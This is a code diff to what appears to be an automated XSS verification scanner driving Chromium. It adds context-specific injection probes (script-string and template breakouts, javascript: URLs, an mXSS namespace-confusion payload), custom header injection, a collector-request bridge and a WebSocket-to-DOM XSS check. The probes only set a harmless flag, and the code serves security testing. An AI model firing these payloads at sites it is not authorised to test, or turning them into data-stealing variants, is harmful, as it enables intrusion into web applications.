@@ -104,6 +104,18 @@ function markerProbe(marker) {
  * No network, no cookie/DOM access, no persistence. This is what separates
  * XSS (execution) from HTML Injection (markup) in v2.3 classification.
  */
+export function contextFixtures(marker) {
+  const flag = `window.__xssExec=(window.__xssExec||[]);window.__xssExec.push('${marker}')`;
+  return [
+    { context: 'html', probe: execProbe(marker) },
+    { context: 'script-string-double', probe: `";${flag};//` },
+    { context: 'script-string-single', probe: `';${flag};//` },
+    { context: 'script-template', probe: '`${(' + flag + ')}`' },
+    { context: 'attribute-url', probe: `javascript:${flag}`, click: true },
+    { context: 'mxss-namespace', probe: `<math><mtext><table><mglyph><style><!--</style><img title="--><img src=x onerror="${flag}">">` },
+  ];
+}
+
 function execProbe(marker) {
   return `<details open data-xss-marker="${marker}" ontoggle="window.__xssExec=(window.__xssExec||[]);window.__xssExec.push('${marker}')"><summary>${marker}</summary></details>`;
 }
@@ -207,7 +219,10 @@ export class BrowserVerifier {
     const records = [];
     let context = null;
     try {
-      context = await this.browser.newContext({ ignoreHTTPSErrors: true });
+      context = await this.browser.newContext({
+        ignoreHTTPSErrors: true,
+        ...(plan.headers && Object.keys(plan.headers).length ? { extraHTTPHeaders: plan.headers } : {}),
+      });
       // Transport bridge: sandboxed Chromium may not reach the cell's
       // localhost directly, so target-origin requests are forwarded by Node
       // (which can) and fulfilled into the browser. Rendering, JS execution,
@@ -224,9 +239,15 @@ export class BrowserVerifier {
             body: attackerBody,
           }).catch(() => {});
         }
+        if (plan.collectorOrigin && reqUrl.origin === plan.collectorOrigin) {
+          // Bridge collector hits through Node (sandboxed Chromium cannot
+          // reach the cell localhost directly).
+          try { await fetch(req.url()); } catch {}
+          return route.fulfill({ status: 204, body: '' }).catch(() => {});
+        }
         if (reqUrl.origin !== targetOrigin) return route.continue().catch(() => {});
         try {
-          const headers = { ...req.headers() };
+          const headers = { ...req.headers(), ...(plan.headers ?? {}) };
           delete headers.host; delete headers['content-length'];
           const res = await fetch(req.url(), {
             method: req.method(), headers,
@@ -287,43 +308,66 @@ export class BrowserVerifier {
           });
         } finally { await page.close().catch(() => {}); }
 
-        // Execution-proof fixture: XSS CONFIRMED only if harmless flag fires.
+        // Execution-proof fixtures per context: XSS CONFIRMED only if the
+        // harmless flag fires in one of html/script-string/template/
+        // attribute-url/mXSS-namespace contexts.
         const execMarker = generateMarker('HEMKEL_BROWSER_EXEC');
-        const eProbe = execProbe(execMarker);
-        const execUrl = new URL(rawUrl);
-        execUrl.searchParams.set(param.name, eProbe);
-        const execPage = await this.openPage(context);
-        try {
-          await execPage.page.goto(execUrl.href, { waitUntil: 'load' }).catch(() => {});
-          await execPage.page.waitForTimeout(350);
-          const obs = await observePage(execPage.page, execMarker);
-          const classification = obs.executed ? 'CONFIRMED'
-            : obs.elementParsed ? 'POTENTIAL' : 'FALSE POSITIVE';
-          const evidence = {
-            marker: execMarker, probe: eProbe, url: execUrl.href, parameter: `query:${param.name}`,
-            proofType: obs.executed ? 'execution' : obs.elementParsed ? 'markup-only' : 'none',
-            executed: Boolean(obs.executed), elementParsed: obs.elementParsed,
-            domSnippet: obs.domSnippet, csp: cspAssessment,
-            consoleErrors: execPage.capture.consoleErrors, pageErrors: execPage.capture.pageErrors,
-            network: execPage.capture.network.slice(0, 10),
-            note: obs.executed
-              ? 'Harmless fixture executed in page origin (window.__xssExec flag only; no network/cookie access).'
-              : obs.elementParsed
-                ? `Markup parsed but execution did not fire${cspAssessment.blocksInlineScript ? ' — CSP blocks inline handlers (' + cspAssessment.grade + ')' : ''}: HTML Injection, XSS unproven.`
-                : 'Execution fixture not parsed; no XSS evidence.',
-          };
-          const saved = await this.saveEvidence(`reflected-exec-${param.name}-${execMarker}`, evidence, execPage.page);
-          record({
-            category: 'REFLECTED XSS', classification, parameter: `query:${param.name}`, url: rawUrl,
-            proofType: evidence.proofType,
-            evidence: obs.executed
-              ? 'Chromium execution proof: harmless fixture fired in page origin (flag-only, no exfiltration)'
-              : obs.elementParsed
-                ? `Chromium: markup parsed but script execution blocked/unproven${cspAssessment.blocksInlineScript ? ' (CSP blocks inline handlers)' : ''} — not XSS-confirmed`
-                : 'Chromium: execution fixture not parsed (absent/escaped)',
-            detail: evidence, evidenceFiles: saved,
-          });
-        } finally { await execPage.page.close().catch(() => {}); }
+        let best = null;
+        for (const fixture of contextFixtures(execMarker)) {
+          const fxUrl = new URL(rawUrl);
+          fxUrl.searchParams.set(param.name, fixture.probe);
+          const fx = await this.openPage(context);
+          try {
+            await fx.page.goto(fxUrl.href, { waitUntil: 'load' }).catch(() => {});
+            await fx.page.waitForTimeout(180);
+            if (fixture.click) {
+              await fx.page.evaluate(() => {
+                for (const a of document.querySelectorAll('a[href^="javascript:"]')) a.click();
+              }).catch(() => {});
+              await fx.page.waitForTimeout(200);
+            }
+            const obs = await observePage(fx.page, execMarker);
+            const candidate = { fixture, obs, url: fxUrl.href, capture: fx.capture, page: fx.page };
+            if (obs.executed) { best = candidate; break; }
+            if (obs.elementParsed) {
+              if (best) await best.page.close().catch(() => {});
+              best = candidate; break;
+            }
+            if (!best || (obs.elementParsed && !best.obs.elementParsed)) {
+              if (best) await best.page.close().catch(() => {});
+              best = candidate;
+            } else await fx.page.close().catch(() => {});
+          } catch { await fx.page.close().catch(() => {}); }
+        }
+        const obs = best.obs;
+        const classification = obs.executed ? 'CONFIRMED'
+          : obs.elementParsed ? 'POTENTIAL' : 'FALSE POSITIVE';
+        const evidence = {
+          marker: execMarker, probe: best.fixture.probe, context: best.fixture.context,
+          url: best.url, parameter: `query:${param.name}`,
+          proofType: obs.executed ? 'execution' : obs.elementParsed ? 'markup-only' : 'none',
+          executed: Boolean(obs.executed), elementParsed: obs.elementParsed,
+          domSnippet: obs.domSnippet, csp: cspAssessment,
+          consoleErrors: best.capture.consoleErrors, pageErrors: best.capture.pageErrors,
+          network: best.capture.network.slice(0, 10),
+          note: obs.executed
+            ? `Harmless ${best.fixture.context} fixture executed in page origin (window.__xssExec flag only; no network/cookie access).`
+            : obs.elementParsed
+              ? `Markup parsed but execution did not fire${cspAssessment.blocksInlineScript ? ' — CSP blocks inline handlers (' + cspAssessment.grade + ')' : ''}: HTML Injection, XSS unproven.`
+              : 'Execution fixtures not parsed in any context; no XSS evidence.',
+        };
+        const saved = await this.saveEvidence(`reflected-exec-${param.name}-${execMarker}`, evidence, best.page);
+        record({
+          category: 'REFLECTED XSS', classification, parameter: `query:${param.name}`, url: rawUrl,
+          proofType: evidence.proofType,
+          evidence: obs.executed
+            ? `Chromium execution proof (${best.fixture.context} context): harmless fixture fired in page origin (flag-only, no exfiltration)`
+            : obs.elementParsed
+              ? `Chromium: markup parsed but script execution blocked/unproven${cspAssessment.blocksInlineScript ? ' (CSP blocks inline handlers)' : ''} — not XSS-confirmed`
+              : 'Chromium: execution fixtures not parsed in any context (absent/escaped)',
+          detail: evidence, evidenceFiles: saved,
+        });
+        await best.page.close().catch(() => {});
       }
 
       // --- DOM XSS: marker element via fragment source, sink tracking
@@ -419,6 +463,42 @@ export class BrowserVerifier {
         } finally {
           await page.close().catch(() => {});
         }
+      }
+
+      // --- WebSocket -> DOM sink execution (lab)
+      for (const ws of (plan.websockets ?? []).slice(0, 2)) {
+        let wsUrl;
+        try {
+          wsUrl = ws.startsWith('ws') ? ws : new URL(ws, rawUrl).href.replace(/^http/, 'ws');
+          if (new URL(wsUrl).hostname !== new URL(rawUrl).hostname) continue;
+        } catch { continue; }
+        const marker = generateMarker('HEMKEL_BROWSER_WS');
+        const probe = execProbe(marker);
+        const { page, capture } = await this.openPage(context);
+        try {
+          await page.goto(rawUrl, { waitUntil: 'load' }).catch(() => {});
+          await page.waitForTimeout(400);
+          await page.evaluate(({ url, data }) => new Promise((resolve) => {
+            const sock = new WebSocket(url);
+            sock.onopen = () => { sock.send(data); setTimeout(resolve, 600); };
+            sock.onerror = () => resolve();
+            setTimeout(resolve, 1500);
+          }), { url: wsUrl, data: probe }).catch(() => {});
+          await page.waitForTimeout(300);
+          const obs = await observePage(page, marker);
+          if (!obs.executed && !obs.elementParsed) continue;
+          const classification = obs.executed ? 'CONFIRMED' : 'POTENTIAL';
+          record({
+            category: 'WEBSOCKET XSS', classification, parameter: `ws:${new URL(wsUrl).pathname}`, url: rawUrl,
+            proofType: obs.executed ? 'execution' : 'none',
+            evidence: obs.executed
+              ? 'Chromium execution proof: WebSocket message reached DOM sink and executed harmless fixture (flag-only)'
+              : 'Chromium: WebSocket fixture did not execute in page DOM',
+            detail: { marker, probe, wsUrl, executed: Boolean(obs.executed), domSnippet: obs.domSnippet,
+              consoleErrors: capture.consoleErrors, network: capture.network.slice(0, 10) },
+            evidenceFiles: await this.saveEvidence(`ws-${marker}`, { marker, wsUrl, executed: Boolean(obs.executed) }, page),
+          });
+        } finally { await page.close().catch(() => {}); }
       }
 
       // --- CSS Injection: marker custom-property rule via style-ish params
